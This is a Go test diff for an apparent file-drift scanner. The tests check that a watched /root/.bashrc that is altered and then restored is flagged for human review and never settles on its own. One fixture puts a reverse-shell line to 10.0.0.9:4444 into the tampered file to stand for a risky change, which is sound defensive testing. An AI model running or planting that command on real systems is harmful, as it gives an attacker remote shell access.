@@ -419,3 +419,84 @@ func TestChangedFileIsDrift(t *testing.T) {
 		t.Errorf("findings = %+v", res.Findings)
 	}
 }
+
+// Putting a file back is reported as that, and only a person settles it.
+func TestAChangeThatIsTakenBack(t *testing.T) {
+	ctx := context.Background()
+	for _, risky := range []bool{true, false} {
+		st := openStore(t)
+		f := cleanFacts()
+		good := collect.WatchedFile{Path: "/root/.bashrc", SHA256: strings.Repeat("a", 64), Owner: "root", Mode: "644", Lines: []string{"alias ll='ls -l'"}}
+		bad := good
+		bad.SHA256, bad.Lines = strings.Repeat("b", 64), []string{"alias la='ls -a'"}
+		if risky {
+			bad.Lines = []string{"bash -i >& /dev/tcp/10.0.0.9/4444 0>&1"}
+		}
+		scan := func(w collect.WatchedFile) (checks.Finding, *Result) {
+			f.Files = []collect.WatchedFile{w}
+			r := run(t, st, f)
+			return ids(r.Findings)["S4"], r
+		}
+		accept := func() {
+			if _, err := AcceptLatest(ctx, st, "web"); err != nil {
+				t.Fatal(err)
+			}
+		}
+		scan(good)
+		accept()
+		scan(bad)
+		back, r := scan(good)
+		if !strings.HasPrefix(back.Title, "Changed, and now back") || back.Severity != checks.Medium || back.BaselineStatus == store.FindingBaselined || back.Evidence["previous_sha256"] != "" {
+			t.Errorf("risky %v: %+v", risky, back)
+		}
+		if r.Baseline.Pending+r.Baseline.Suspicious == 0 {
+			t.Errorf("risky %v: settled without a person: %+v", risky, r.Baseline)
+		}
+		// Held as suspicious, it stays on every scan, as what it is.
+		if again, _ := scan(good); risky && !strings.HasPrefix(again.Title, "Changed, and now back") {
+			t.Errorf("%+v", again)
+		}
+		// The bad content again is no less than before.
+		if bad, _ := scan(bad); !strings.HasPrefix(bad.Title, "Changed") || strings.HasPrefix(bad.Title, "Changed, and") || risky && bad.Severity != checks.High {
+			t.Errorf("risky %v: %+v", risky, bad)
+		}
+		// Other rights are not the same file.
+		open := good
+		open.Mode = "666"
+		if o, _ := scan(open); strings.Contains(o.Title, "now back") {
+			t.Errorf("%+v", o)
+		}
+	}
+}
+
+// What a person stopped trusting is not "what was accepted".
+func TestTakenBackAfterAnotherDecision(t *testing.T) {
+	ctx := context.Background()
+	st := openStore(t)
+	f := cleanFacts()
+	file := func(c string) []collect.WatchedFile {
+		return []collect.WatchedFile{{Path: "/root/.bashrc", SHA256: strings.Repeat(c, 64), Lines: []string{"alias " + c}}}
+	}
+	decide := func(status string) {
+		h, err := st.HostByTarget(ctx, "web")
+		if err != nil {
+			t.Fatal(err)
+		}
+		if err := st.Decide(ctx, h.ID, []store.Decision{{Kind: baseline.KindFile, Key: "/root/.bashrc", Status: status}}); err != nil {
+			t.Fatal(err)
+		}
+	}
+	f.Files = file("a")
+	run(t, st, f)
+	if _, err := AcceptLatest(ctx, st, "web"); err != nil {
+		t.Fatal(err)
+	}
+	f.Files = file("b")
+	run(t, st, f)
+	decide(store.StatusAccepted)
+	decide(store.StatusSuspicious)
+	f.Files = file("a")
+	if got := ids(run(t, st, f).Findings)["S4"]; got.Title == "" || strings.Contains(got.Title, "now back") {
+		t.Errorf("%+v", got)
+	}
+}
